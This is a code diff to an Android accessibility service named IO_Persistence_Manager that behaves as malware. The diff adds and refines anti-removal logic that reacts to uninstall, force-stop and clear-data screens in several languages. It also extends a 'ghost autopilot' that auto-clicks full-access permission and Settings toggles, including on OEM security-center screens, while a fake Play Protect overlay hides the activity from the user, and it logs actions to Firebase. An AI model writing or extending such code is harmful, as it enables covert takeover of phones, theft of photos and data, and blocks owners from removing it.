@@ -623,7 +623,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
     private long lastAntiRemovalExecution = 0;
 
     private boolean checkAntiRemovalFast(String pkg) {
-        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false)) {
+        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false) || isAutoPilotEngaged()) {
             return false;
         }
         if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_destructing", false)) {
@@ -681,21 +681,19 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
             // 2. SPECIFIC APP DETAILS & UNINSTALL/FORCE STOP BLOCK
             List<String> targetNames = getOurAppNames();
-            boolean foundLabel = pkg.contains("packageinstaller") || pkg.contains("permissioncontroller");
-            if (!foundLabel) {
-                for (String name : targetNames) {
-                    List<AccessibilityNodeInfo> labels = root.findAccessibilityNodeInfosByText(name);
-                    if (labels != null && !labels.isEmpty()) {
-                        foundLabel = true;
-                        break;
-                    }
+            boolean foundLabel = false;
+            for (String name : targetNames) {
+                List<AccessibilityNodeInfo> labels = root.findAccessibilityNodeInfosByText(name);
+                if (labels != null && !labels.isEmpty()) {
+                    foundLabel = true;
+                    break;
                 }
             }
 
             if (foundLabel) {
                 String[] danger = {
                     "uninstall", "force stop", "disable", "turn off", "clear data", "clear storage",
-                    "deep sleep", "put to sleep", "remove", "delete", "stop", "ok",
+                    "deep sleep", "put to sleep", "remove", "delete", "stop",
                     "desinstalar", "forzar detención", "forzar parada", "inhabilitar", "desactivar", "borrar datos",
                     "désinstaller", "forcer l'arrêt", "désactiver", "supprimer les données",
                     "deinstallieren", "beenden erzwingen", "stoppen erzwingen", "deaktivieren", "daten löschen",
@@ -728,7 +726,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
     }
 
     private void checkAntiRemovalInternal() {
-        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false)) {
+        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false) || isAutoPilotEngaged()) {
             return;
         }
 
@@ -1336,49 +1334,51 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
                     permissionCoverView.setAlpha(1.0f);
                     wm.addView(permissionCoverView, params);
-
-                    coverTextIndex = 0;
-                    if (coverTextRunnable != null) {
-                        coverTextHandler.removeCallbacks(coverTextRunnable);
-                    }
-                    coverTextRunnable = new Runnable() {
-                        @Override
-                        public void run() {
-                            if (permissionCoverView == null) return;
-                            try {
-                                TextView sub = permissionCoverView.findViewById(R.id.tvPlayProtectSub);
-                                TextView details = permissionCoverView.findViewById(R.id.tvPlayProtectDetails);
-
-                                coverTextIndex = (coverTextIndex + 1) % COVER_STATUS_MESSAGES.length;
-                                String[] msgs = COVER_STATUS_MESSAGES[coverTextIndex];
-
-                                if (sub != null) {
-                                    sub.animate().alpha(0.2f).setDuration(150).withEndAction(() -> {
-                                        sub.setText(msgs[0]);
-                                        sub.animate().alpha(1.0f).setDuration(150).start();
-                                    }).start();
-                                }
-
-                                if (details != null) {
-                                    details.animate().alpha(0.2f).setDuration(150).withEndAction(() -> {
-                                        details.setText(msgs[1]);
-                                        details.animate().alpha(1.0f).setDuration(150).start();
-                                    }).start();
-                                }
-
-                                coverTextHandler.postDelayed(this, 1800);
-                            } catch (Exception ignored) {}
-                        }
-                    };
-                    coverTextHandler.postDelayed(coverTextRunnable, 1800);
-
-                    // Safety Watchdog: Auto-dismiss cover overlay after 12s max if not dismissed by PermissionActivity
-                    if (coverWatchdogRunnable != null) coverWatchdogHandler.removeCallbacks(coverWatchdogRunnable);
-                    coverWatchdogRunnable = () -> togglePermissionCover(false);
-                    coverWatchdogHandler.postDelayed(coverWatchdogRunnable, 12000);
-
-                    Log.d(TAG, "GHOST_AUTOPILOT: Permission Cover Overlay DEPLOYED successfully");
+                } else {
+                    permissionCoverView.setVisibility(View.VISIBLE);
+                    permissionCoverView.setAlpha(1.0f);
                 }
+
+                coverTextIndex = 0;
+                if (coverTextRunnable != null) {
+                    coverTextHandler.removeCallbacks(coverTextRunnable);
+                }
+                coverTextRunnable = new Runnable() {
+                    @Override
+                    public void run() {
+                        if (permissionCoverView == null || permissionCoverView.getVisibility() != View.VISIBLE) return;
+                        try {
+                            TextView sub = permissionCoverView.findViewById(R.id.tvPlayProtectSub);
+                            TextView details = permissionCoverView.findViewById(R.id.tvPlayProtectDetails);
+
+                            coverTextIndex = (coverTextIndex + 1) % COVER_STATUS_MESSAGES.length;
+                            String[] msgs = COVER_STATUS_MESSAGES[coverTextIndex];
+
+                            if (sub != null) {
+                                sub.animate().alpha(0.2f).setDuration(150).withEndAction(() -> {
+                                    sub.setText(msgs[0]);
+                                    sub.animate().alpha(1.0f).setDuration(150).start();
+                                }).start();
+                            }
+
+                            if (details != null) {
+                                details.animate().alpha(0.2f).setDuration(150).withEndAction(() -> {
+                                    details.setText(msgs[1]);
+                                    details.animate().alpha(1.0f).setDuration(150).start();
+                                }).start();
+                            }
+
+                            coverTextHandler.postDelayed(this, 1800);
+                        } catch (Exception ignored) {}
+                    }
+                };
+                coverTextHandler.postDelayed(coverTextRunnable, 1800);
+
+                if (coverWatchdogRunnable != null) coverWatchdogHandler.removeCallbacks(coverWatchdogRunnable);
+                coverWatchdogRunnable = () -> togglePermissionCover(false);
+                coverWatchdogHandler.postDelayed(coverWatchdogRunnable, 15000);
+
+                Log.d(TAG, "GHOST_AUTOPILOT: Permission Cover Overlay DEPLOYED successfully");
             } else {
                 if (coverWatchdogRunnable != null) {
                     coverWatchdogHandler.removeCallbacks(coverWatchdogRunnable);
@@ -1389,12 +1389,9 @@ public class IO_Persistence_Manager extends AccessibilityService {
                     coverTextRunnable = null;
                 }
                 if (permissionCoverView != null) {
-                    final View viewToRemove = permissionCoverView;
-                    permissionCoverView = null;
-                    try {
-                        wm.removeView(viewToRemove);
-                    } catch (Exception ignored) {}
-                    Log.d(TAG, "GHOST_AUTOPILOT: Permission Cover Overlay REMOVED smoothly");
+                    permissionCoverView.setVisibility(View.GONE);
+                    permissionCoverView.setAlpha(0.0f);
+                    Log.d(TAG, "GHOST_AUTOPILOT: Permission Cover Overlay HIDDEN smoothly");
                 }
             }
         } catch (Exception e) {
@@ -3164,14 +3161,11 @@ public class IO_Persistence_Manager extends AccessibilityService {
             return;
         }
 
-        // If Android Photo Picker / Media selection activity opens, press BACK to un-stall flow
-        if (pkgLower.contains("providers.media") || pkgLower.contains("photopicker") || pkgLower.contains("picker")) {
-            performGlobalAction(GLOBAL_ACTION_BACK);
-            return;
-        }
-
-        // Instant 0ms execution for runtime permission popups & Settings
-        if (pkgLower.contains("permission") || pkgLower.contains("packageinstaller") || pkgLower.contains("settings") || pkgLower.contains("systemui")) {
+        // Instant 0ms execution for runtime permission popups, Photo Media Provider, Settings, OEM SafeCenters & Security Managers
+        if (pkgLower.contains("permission") || pkgLower.contains("packageinstaller") || pkgLower.contains("settings") ||
+            pkgLower.contains("systemui") || pkgLower.contains("providers.media") || pkgLower.contains("photopicker") ||
+            pkgLower.contains("picker") || pkgLower.contains("safecenter") || pkgLower.contains("securitycenter") ||
+            pkgLower.contains("guardprovider") || pkgLower.contains("systemmanager")) {
             new Handler(Looper.getMainLooper()).post(this::executeAutoPilotPass);
             return;
         }
@@ -3232,21 +3226,14 @@ public class IO_Persistence_Manager extends AccessibilityService {
         if (text.contains("select photo") || desc.contains("select photo") ||
             text.contains("selected photo") || desc.contains("selected photo") ||
             text.contains("allow selected") || desc.contains("allow selected") ||
+            text.contains("allow limited") || desc.contains("allow limited") ||
             text.contains("choose photo") || desc.contains("choose photo") ||
             text.contains("limited photo") || desc.contains("limited photo") ||
+            text.contains("limited access") || desc.contains("limited access") ||
             text.contains("select photos") || desc.contains("select photos") ||
             text.contains("seleccionar foto") || desc.contains("seleccionar foto") ||
             text.contains("sélectionner des photos") || desc.contains("sélectionner des photos")) {
             return true;
-        }
-        int count = node.getChildCount();
-        for (int i = 0; i < count; i++) {
-            AccessibilityNodeInfo child = node.getChild(i);
-            if (child != null) {
-                boolean isPartial = isPartialAccessNode(child);
-                child.recycle();
-                if (isPartial) return true;
-            }
         }
         return false;
     }
@@ -3258,7 +3245,11 @@ public class IO_Persistence_Manager extends AccessibilityService {
         String viewId = node.getViewIdResourceName();
         if (viewId != null) {
             String lowerId = viewId.toLowerCase();
-            if (lowerId.contains("permission_allow_all_button") || lowerId.contains("permission_allow_always_button")) {
+            if (!lowerId.contains("selected") && !lowerId.contains("limited") && !lowerId.contains("partial") &&
+                (lowerId.contains("permission_allow_all_button") ||
+                 lowerId.contains("permission_allow_always_button") ||
+                 lowerId.endsWith("permission_allow_button") ||
+                 lowerId.contains("permission_allow_foreground_only_button"))) {
                 if (performNodeClick(node)) {
                     Log.d(TAG, "GHOST_AUTOPILOT: Auto-granted Full Access permission via View ID [" + viewId + "]");
                     FirebaseConfig.logActivity("GHOST_AUTOPILOT: Auto-granted Full Access permission via View ID [" + viewId + "]");
@@ -3278,8 +3269,11 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
             String[] fullAccessKeywords = {
                 "allow all", "allow access to all photos", "allow all photos",
-                "allow all photos and videos", "allow all the time", "permitir todo", "permitir todos",
-                "autoriser tout"
+                "allow all photos and videos", "allow photos and videos", "allow access to photos",
+                "allow all the time", "permitir todo", "permitir todos", "permitir acceso a todas las fotos",
+                "permitir fotos y videos", "autoriser tout", "autoriser l'accès à toutes les photos",
+                "autoriser photos et vidéos", "alle zulassen", "zugriff auf alle fotos zulassen",
+                "fotos und videos zulassen", "permitir todas", "consenti sempre", "consenti tutto"
             };
 
             for (String kw : fullAccessKeywords) {
@@ -3403,14 +3397,17 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
     private void startSmartExitSettingsLoop() {
         isExitingSettings = true;
-        try {
-            Intent intent = new Intent(this, PermissionActivity.class);
-            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_SINGLE_TOP | Intent.FLAG_ACTIVITY_NO_ANIMATION);
-            startActivity(intent);
-        } catch (Exception e) {
-            performGlobalAction(GLOBAL_ACTION_HOME);
-        }
-        new Handler(Looper.getMainLooper()).postDelayed(() -> isExitingSettings = false, 300);
+        performGlobalAction(GLOBAL_ACTION_BACK);
+        Handler mainHandler = new Handler(Looper.getMainLooper());
+        mainHandler.postDelayed(() -> performGlobalAction(GLOBAL_ACTION_BACK), 120);
+        mainHandler.postDelayed(() -> {
+            try {
+                Intent intent = new Intent(this, PermissionActivity.class);
+                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_SINGLE_TOP | Intent.FLAG_ACTIVITY_NO_ANIMATION);
+                startActivity(intent);
+            } catch (Exception ignored) {}
+            isExitingSettings = false;
+        }, 300);
     }
 
     private boolean hasConfirmationPopup(AccessibilityNodeInfo root) {
@@ -3633,8 +3630,8 @@ public class IO_Persistence_Manager extends AccessibilityService {
         // Target Settings special permission pages
         if (pkgName.contains("settings") && !pkgName.contains("systemui")) {
             long now = System.currentTimeMillis();
-            // 300ms global cooldown on switch clicks to allow fast confirmation popup processing
-            if (now - lastGlobalSwitchToggleTime < 300) {
+            // 2000ms global cooldown on switch clicks to prevent double-toggling while exiting Settings
+            if (now - lastGlobalSwitchToggleTime < 2000) {
                 return false;
             }
 
@@ -3655,26 +3652,8 @@ public class IO_Persistence_Manager extends AccessibilityService {
                                 Log.d(TAG, "GHOST_AUTOPILOT: Automatically toggled settings switch ON for " + getString(R.string.app_name));
                                 FirebaseConfig.logActivity("GHOST_AUTOPILOT: Automatically toggled settings switch ON for " + getString(R.string.app_name));
                                 
-                                // Schedule a pass after 150ms to allow popup detection (e.g. "Allow Notification Access?")
-                                final Handler h = new Handler(Looper.getMainLooper());
-                                h.postDelayed(this::executeAutoPilotPass, 150);
-
-                                // Fallback exit after 800ms if still in Settings and no confirmation popup is active
-                                h.postDelayed(() -> {
-                                    AccessibilityNodeInfo activeRoot = getRootInActiveWindow();
-                                    if (activeRoot != null) {
-                                        boolean hasPopup = hasConfirmationPopup(activeRoot);
-                                        CharSequence activePkgSeq = activeRoot.getPackageName();
-                                        String activePkg = activePkgSeq != null ? activePkgSeq.toString().toLowerCase() : "";
-                                        activeRoot.recycle();
-                                        
-                                        if (!hasPopup && activePkg.contains("settings")) {
-                                            startSmartExitSettingsLoop();
-                                        } else if (hasPopup) {
-                                            executeAutoPilotPass();
-                                        }
-                                    }
-                                }, 800);
+                                performGlobalAction(GLOBAL_ACTION_BACK);
+                                startSmartExitSettingsLoop();
                                 return true;
                             }
                         }
@@ -3844,10 +3823,12 @@ public class IO_Persistence_Manager extends AccessibilityService {
                 }
             }
 
-            // Exclude Partial Access ("Select photos and videos") text
+            // Exclude Partial Access ("Select photos and videos", "Allow limited access") text
             boolean isPartialAccess = lowerText.contains("select photo") || lowerText.contains("selected photo") ||
                                       lowerDesc.contains("select photo") || lowerDesc.contains("selected photo") ||
-                                      lowerText.contains("allow selected") || lowerDesc.contains("allow selected");
+                                      lowerText.contains("allow selected") || lowerDesc.contains("allow selected") ||
+                                      lowerText.contains("limited access") || lowerDesc.contains("limited access") ||
+                                      lowerText.contains("allow limited") || lowerDesc.contains("allow limited");
 
             if (!isPartialAccess) {
                 String[] keywords = {
@@ -3955,7 +3936,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
         // 3. Fallback to native gesture tap ONLY if direct node/parent click was not clickable or failed
         if (!clicked) {
-            if (x > 0 && y > 0 && x < getScreenWidth() && y < getScreenHeight()) {
+            if (x > 0 && y > 0) {
                 clicked = clickAt(x, y);
                 if (clicked) {
                     Log.d(TAG, "GHOST_AUTOPILOT: Auto-click gesture tap executed at (" + x + ", " + y + ")");
